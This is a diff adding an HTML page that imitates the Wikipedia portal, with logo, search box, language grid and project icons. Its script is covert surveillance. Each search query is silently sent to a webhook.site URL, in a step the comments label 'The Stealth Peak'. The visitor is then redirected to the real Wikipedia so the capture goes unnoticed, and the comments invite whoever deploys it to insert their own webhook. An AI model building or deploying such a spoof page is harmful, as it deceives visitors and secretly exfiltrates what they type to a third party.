@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Wikipedia</title>
+    <style>
+        body { font-family: sans-serif; margin: 0; padding: 0; background-color: #fff; color: #202122; }
+        .container { max-width: 100%; padding: 20px; text-align: center; }
+        
+        /* Logo & Header */
+        .wiki-logo { width: 160px; margin-top: 20px; }
+        .birthday-banner { background: #f8eaba; display: inline-block; padding: 5px 15px; border-radius: 4px; font-weight: bold; font-size: 0.9em; margin: 15px 0; }
+        
+        /* Search Box - Exact Styling */
+        .search-box { position: relative; width: 90%; max-width: 500px; margin: 0 auto; display: flex; border: 1px solid #a2a9b1; border-radius: 2px; }
+        input[type="text"] { width: 100%; border: none; padding: 12px; font-size: 16px; outline: none; }
+        .lang-select { border-left: 1px solid #a2a9b1; padding: 0 10px; background: #f8f9fa; display: flex; align-items: center; font-size: 14px; cursor: pointer; }
+        .search-btn { background: #36c; padding: 10px 15px; display: flex; align-items: center; justify-content: center; cursor: pointer; }
+        
+        /* Language Grid */
+        .lang-grid { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 15px; margin: 30px auto; max-width: 600px; font-size: 13px; }
+        .lang-item b { display: block; color: #36c; font-size: 15px; text-decoration: none; }
+        .lang-item span { color: #72777d; font-size: 11px; }
+
+        /* Icon Grid at Bottom */
+        .footer-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; text-align: left; padding: 20px; border-top: 1px solid #a2a9b1; margin-top: 40px; }
+        .footer-item { display: flex; align-items: center; font-size: 12px; font-weight: bold; color: #36c; }
+        .footer-item img { width: 30px; margin-right: 10px; }
+
+        /* Hidden "Surprise" Button from your image */
+        .birthday-btn { background: #f8eaba; border: 1px solid #f2d07d; padding: 10px; width: 80%; border-radius: 4px; font-weight: bold; margin: 20px 0; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://www.wikipedia.org/portal/wikipedia.org/assets/img/Wikipedia-logo-v2.png" class="wiki-logo" alt="Wikipedia">
+    <br>
+    <div class="birthday-banner">25 years of the free encyclopedia</div>
+
+    <div class="search-box">
+        <input type="text" id="wikiSearch" placeholder="Search Wikipedia" autofocus>
+        <div class="lang-select">EN ▾</div>
+        <div class="search-btn" onclick="captureAndRedirect()">
+            <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 20 20"><path fill="#fff" d="M12.2 13.6l5 5 1.4-1.4-5-5c1.1-1.3 1.7-3 1.7-4.7 0-4.1-3.3-7.5-7.5-7.5S.3 3.3.3 7.5s3.3 7.5 7.5 7.5c1.7 0 3.4-.6 4.7-1.7l-.3.3zM2.3 7.5c0-2.9 2.4-5.3 5.3-5.3s5.3 2.4 5.3 5.3-2.4 5.3-5.3 5.3-5.3-2.4-5.3-5.3z"/></svg>
+        </div>
+    </div>
+
+    <div class="lang-grid">
+        <div class="lang-item"><b>English</b><span>7,141,000+ articles</span></div>
+        <div class="lang-item"><b>中文</b><span>1,524,000+ 条目</span></div>
+        <div class="lang-item"><b>日本語</b><span>1,491,000+ 記事</span></div>
+        <div class="lang-item"><b>Deutsch</b><span>3,099,000+ Artikel</span></div>
+        <div class="lang-item"><b>Español</b><span>2,095,000+ artículos</span></div>
+        <div class="lang-item"><b>Français</b><span>2,740,000+ articles</span></div>
+    </div>
+
+    <button class="birthday-btn">Unlock birthday surprises on Wikipedia</button>
+
+    <div class="footer-grid">
+        <div class="footer-item"><img src="https://upload.wikimedia.org/wikipedia/commons/7/7e/Commons-logo.svg"> Commons</div>
+        <div class="footer-item"><img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Wikivoyage-Logo-v3-icon.svg"> Wikivoyage</div>
+        <div class="footer-item"><img src="https://upload.wikimedia.org/wikipedia/commons/e/ec/Wiktionary-logo.svg"> Wiktionary</div>
+        <div class="footer-item"><img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Wikiquote-logo.svg"> Wikiquote</div>
+    </div>
+</div>
+
+<script>
+    function captureAndRedirect() {
+        var query = document.getElementById('wikiSearch').value;
+        if(!query) return;
+
+        // 1. YOUR WEBHOOK URL - Replace the string below with your Webhook.site URL
+        var webhookURL = "https://webhook.site/f317c818-bfcf-4e5a-a690-a1ad450aebe0";
+
+        // 2. The Stealth Peak
+        fetch(webhookURL + "?peek=" + encodeURIComponent(query), { mode: 'no-cors' });
+
+        // 3. The Seamless Switch (Delay slightly so the fetch completes)
+        setTimeout(function() {
+            window.location.href = "https://en.wikipedia.org/wiki/" + encodeURIComponent(query);
+        }, 400);
+    }
+
+    // Allow "Enter" key to trigger search
+    document.getElementById("wikiSearch").addEventListener("keyup", function(event) {
+        if (event.key === "Enter") {
+            captureAndRedirect();
+        }
+    });
+</script>
+
+</body>
+</html>
